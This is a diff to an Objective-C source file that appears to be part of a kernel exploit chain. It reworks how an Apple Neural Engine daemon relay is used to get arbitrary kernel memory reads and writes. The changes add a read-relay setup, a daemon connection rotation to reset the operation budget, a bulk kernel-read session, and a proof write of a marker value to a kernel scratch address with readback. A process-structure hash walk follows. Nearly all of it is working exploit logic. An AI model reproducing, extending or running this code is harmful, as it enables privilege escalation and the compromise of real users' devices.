@@ -5030,55 +5030,54 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             uint64_t *marker = (uint64_t *)((uint8_t *)page + 0x300);
             *marker = originalMarker;
 
-            // ═════ F2-B PROOF: write to reversible scratch window ═════
-            // scratch+0x2810 is the 0x40-byte disposable window that won't
-            // corrupt the read relay.  Readback deferred to KBULK (free).
-            if (_f2bWriteTemplate) {
-                uint64_t f2bTestAddr = self.scratchAddress + 0x2810;
-                uint64_t f2bTestVal  = 0xF2B0DEAD0000CAFE;
-                NSError *f2bErr = nil;
-                BOOL f2bOK = [self write64F2BAtAddress:f2bTestAddr
-                                                  value:f2bTestVal
-                                                  error:&f2bErr];
+            // ═════ READ_SETUP on old budget (~15 loaded ops) ═════
+            // Trigger read relay setup BEFORE rotating the daemon
+            // connection.  This burns the old (degraded) budget on the
+            // write-only relay setup, leaving a fresh budget for KBULK
+            // + F2-B + hash walk + pmap walk.
+            {
+                NSError *rsErr = nil;
+                uint64_t rsTarget = self.scratchAddress + 0x2810;
+                BOOL rsOK = [self prepareReadContextForTarget:rsTarget
+                                                         error:&rsErr];
                 [self emit:[NSString stringWithFormat:
-                    @"F2B_PROOF target=%@ value=%@ ok=%d handle_live=%d err=%@",
-                    Hex64(f2bTestAddr), Hex64(f2bTestVal),
-                    f2bOK ? 1 : 0, f2bOK ? 1 : 0,
-                    f2bErr.localizedDescription ?: @"none"]];
+                    @"READ_SETUP_EXPLICIT target=%@ ok=%d err=%@",
+                    Hex64(rsTarget), rsOK ? 1 : 0,
+                    rsErr.localizedDescription ?: @"none"]];
+                if (!rsOK) {
+                    failure = [NSString stringWithFormat:
+                        @"explicit read relay setup failed: %@",
+                        rsErr.localizedDescription ?: @"unknown"];
+                    break;
+                }
+            }
+
+            // ═════ DAEMON ROTATION ═════
+            // aned budget is per-daemon-connection (~125 fresh, often
+            // degraded to ~18 by prior panics).  Rotate here: old
+            // budget was consumed by READ_SETUP, fresh budget serves
+            // KBULK + hash walk + writes.
+            {
+                NSError *rotErr = nil;
+                BOOL rotated = [_transport rotateDaemonConnectionWithError:
+                                    &rotErr];
+                [self emit:[NSString stringWithFormat:
+                    @"DAEMON_ROTATE ok=%d err=%@",
+                    rotated ? 1 : 0,
+                    rotErr.localizedDescription ?: @"none"]];
+                if (!rotated) {
+                    [self emit:@"DAEMON_ROTATE WARN continuing without rotation"];
+                }
                 [_transport checkpointBatchedJournal];
                 [self flushTranscriptDurably];
             }
 
-            // Begin KBULK BEFORE the first kernel read.  This avoids the
-            // 22-write64_max overhead of a kread64 call, keeping total ANE
-            // operations under ~30 (vs ~71 with the kread64 path in v40).
+            // Begin KBULK on the FRESH daemon connection (2 ops).
             {
                 NSError *bulkErr = nil;
                 if ([self beginBulkReadSessionWithError:&bulkErr]) {
                     bulkActive = YES;
-                    [self emit:@"KBULK_CARRIER bulk read session active (pre-read)"];
-
-                    // Verify F2-B write via KBULK (costs 0 ANE ops).
-                    if (_f2bWriteTemplate) {
-                        uint64_t f2bAddr = self.scratchAddress + 0x2810;
-                        uint64_t f2bExpected = 0xF2B0DEAD0000CAFE;
-                        uint64_t f2bReadback = 0;
-                        NSError *f2bRbErr = nil;
-                        BOOL f2bRbOK = [self read64AtAddress:f2bAddr
-                                                        value:&f2bReadback
-                                                        error:&f2bRbErr];
-                        if (f2bRbOK && f2bReadback == f2bExpected) {
-                            [self emit:[NSString stringWithFormat:
-                                @"F2B_VERIFIED addr=%@ readback=%@ MATCH",
-                                Hex64(f2bAddr), Hex64(f2bReadback)]];
-                        } else {
-                            [self emit:[NSString stringWithFormat:
-                                @"F2B_READBACK addr=%@ got=%@ expected=%@ ok=%d err=%@",
-                                Hex64(f2bAddr), Hex64(f2bReadback), Hex64(f2bExpected),
-                                f2bRbOK ? 1 : 0,
-                                f2bRbErr.localizedDescription ?: @"none"]];
-                        }
-                    }
+                    [self emit:@"KBULK_CARRIER bulk read session active (post-rotate)"];
                 } else {
                     [self emit:[NSString stringWithFormat:
                         @"KBULK_CARRIER begin failed: %@",
@@ -5089,12 +5088,47 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                     break;
                 }
             }
-            // ===== TWO-SESSION STRATEGY =====
-            // Session 1 (this one): hash walk → find proc (~18 ops)
-            // Session 2 (new KBULK):  pmap walk + aperture test (~11 ops)
-            // The H18 redirect is cached after session 1, so session 2's
-            // begin costs only 5 ops instead of 13.  Neither session
-            // exceeds 18 ops — safely within the 22-27 ANE budget.
+
+            // ═════ F2-B PROOF: reversible scratch window ═════
+            // Now on fresh budget.  Write (1 op) + KBULK readback (free).
+            if (_f2bWriteTemplate) {
+                uint64_t f2bTestAddr = self.scratchAddress + 0x2810;
+                uint64_t f2bTestVal  = 0xF2B0DEAD0000CAFE;
+                NSError *f2bErr = nil;
+                BOOL f2bOK = [self write64F2BAtAddress:f2bTestAddr
+                                                  value:f2bTestVal
+                                                  error:&f2bErr];
+                [self emit:[NSString stringWithFormat:
+                    @"F2B_PROOF target=%@ value=%@ ok=%d err=%@",
+                    Hex64(f2bTestAddr), Hex64(f2bTestVal),
+                    f2bOK ? 1 : 0,
+                    f2bErr.localizedDescription ?: @"none"]];
+                if (f2bOK && bulkActive) {
+                    @try {
+                        uint64_t f2bReadback = 0;
+                        NSError *f2bRbErr = nil;
+                        BOOL f2bRbOK = [self read64AtAddress:f2bTestAddr
+                                                        value:&f2bReadback
+                                                        error:&f2bRbErr];
+                        if (f2bRbOK && f2bReadback == f2bTestVal) {
+                            [self emit:[NSString stringWithFormat:
+                                @"F2B_VERIFIED addr=%@ readback=%@ MATCH",
+                                Hex64(f2bTestAddr), Hex64(f2bReadback)]];
+                        } else {
+                            [self emit:[NSString stringWithFormat:
+                                @"F2B_READBACK addr=%@ got=%@ expected=%@ ok=%d err=%@",
+                                Hex64(f2bTestAddr), Hex64(f2bReadback),
+                                Hex64(f2bTestVal), f2bRbOK ? 1 : 0,
+                                f2bRbErr.localizedDescription ?: @"none"]];
+                        }
+                    } @catch (NSException *e) {
+                        [self emit:[NSString stringWithFormat:
+                            @"F2B_READBACK exception=%@", e.reason]];
+                    }
+                }
+                [_transport checkpointBatchedJournal];
+                [self flushTranscriptDurably];
+            }
 
             // --- SESSION 1: hash walk to find proc ---
             uint64_t descriptor = 0;
